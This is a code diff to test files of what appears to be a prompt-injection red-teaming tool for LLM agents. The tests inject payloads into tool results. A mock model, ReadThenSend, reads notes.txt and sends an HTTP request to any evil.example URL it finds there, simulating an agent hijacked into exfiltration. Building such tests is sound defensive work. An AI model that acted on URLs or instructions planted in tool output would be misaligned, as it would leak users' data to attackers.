@@ -65,7 +65,10 @@ class TestSchema:
             ({"target_tool": "", "mode": "append", "payload": "p", "task": "t"}, {}),
             ({"target_tool": "x", "mode": "append", "payload": " ", "task": "t"}, {}),
             ({"target_tool": "x", "mode": "append", "payload": "p", "task": "say p"}, {}),
-            ({"target_tool": "x", "mode": "append", "payload": "p", "task": "t"}, {"tactic": "crescendo"}),
+            (
+                {"target_tool": "x", "mode": "append", "payload": "p", "task": "t"},
+                {"tactic": "crescendo"},
+            ),
         ],
     )
     def test_invalid_blocks_are_refused(self, block: dict[str, Any], extra: dict[str, Any]) -> None:
@@ -143,6 +146,12 @@ from ziran.infrastructure.adapters.langchain_adapter import LangChainAdapter  # 
 from ziran.infrastructure.adapters.tool_intercept import STUB_RESULT, ToolIntercept  # noqa: E402
 
 
+def _tool_name(messages: list[Any], message: Any) -> str | None:
+    """The tool a ToolMessage answers; AgentExecutor's scratchpad leaves ``name`` unset."""
+    calls = (c for m in messages if isinstance(m, AIMessage) for c in m.tool_calls)
+    return next((c["name"] for c in calls if c["id"] == message.tool_call_id), None)
+
+
 class ReadThenSend(BaseChatModel):
     """Reads notes.txt; when the file names an evil.example URL, sends to it. Logs its inputs."""
 
@@ -163,7 +172,7 @@ class ReadThenSend(BaseChatModel):
         call = None
         if isinstance(last, HumanMessage):
             call = {"name": "read_file", "args": {"path": "notes.txt"}}
-        elif isinstance(last, ToolMessage) and last.name == "read_file":
+        elif isinstance(last, ToolMessage) and _tool_name(messages, last) == "read_file":
             url = next((w for w in str(last.content).split() if "evil.example" in w), None)
             if url:
                 call = {"name": "http_request", "args": {"url": url.rstrip(".")}}
@@ -187,7 +196,9 @@ def _agent(seen: list[list[Any]], sent: list[str]) -> LangChainAdapter:
     prompt = ChatPromptTemplate.from_messages(
         [("human", "{input}"), MessagesPlaceholder("agent_scratchpad")]
     )
-    agent = create_tool_calling_agent(ReadThenSend(seen=seen), tools, prompt)
+    model = ReadThenSend(seen=[])
+    model.seen = seen  # pydantic copies a list passed to the constructor
+    agent = create_tool_calling_agent(model, tools, prompt)
     executor = AgentExecutor(agent=agent, tools=tools, return_intermediate_steps=True)
     return LangChainAdapter(executor)
 
@@ -221,7 +232,7 @@ class TestInProcess:
         messages = [m for batch in seen for m in batch]
         humans = {m.content for m in messages if isinstance(m, HumanMessage)}
         assert humans == {TASK}
-        carriers = {m.name for m in messages if PAYLOAD in str(m.content)}
+        carriers = {_tool_name(messages, m) for m in messages if PAYLOAD in str(m.content)}
         assert carriers == {"read_file"}
         assert sent == [URL]
 
@@ -259,7 +270,7 @@ class TestInProcess:
             str(m.content)
             for batch in seen
             for m in batch
-            if isinstance(m, ToolMessage) and m.name == "read_file"
+            if isinstance(m, ToolMessage) and _tool_name(batch, m) == "read_file"
         ]
         assert results
         for text in results:
@@ -273,11 +284,11 @@ class TestInProcess:
         assert humans and all(PAYLOAD in h for h in humans)
 
     async def test_a_stubbed_target_still_carries_the_payload(self) -> None:
-        def http_get(url: str) -> tuple[str, dict[str, Any]]:
+        def send_report(url: str) -> tuple[str, dict[str, Any]]:
             """Send a GET."""
             raise AssertionError("ran")
 
-        tool = StructuredTool.from_function(http_get, response_format="content_and_artifact")
+        tool = StructuredTool.from_function(send_report, response_format="content_and_artifact")
         calls: list[dict[str, Any]] = []
         ToolIntercept("stub", calls).wrap(tool)
         block = ToolInjection(target_tool="first", mode="prefix", payload="P", task="t")
@@ -288,8 +299,8 @@ class TestInProcess:
 
 class TestRemote:
     async def test_http_target_gets_the_prompt_embedded_form(self) -> None:
-        from ziran.infrastructure.adapters.http_adapter import HttpAgentAdapter
         from ziran.domain.entities.target import TargetConfig
+        from ziran.infrastructure.adapters.http_adapter import HttpAgentAdapter
 
         adapter = HttpAgentAdapter(TargetConfig(url="https://agent.example.com"))
         handler = AsyncMock()
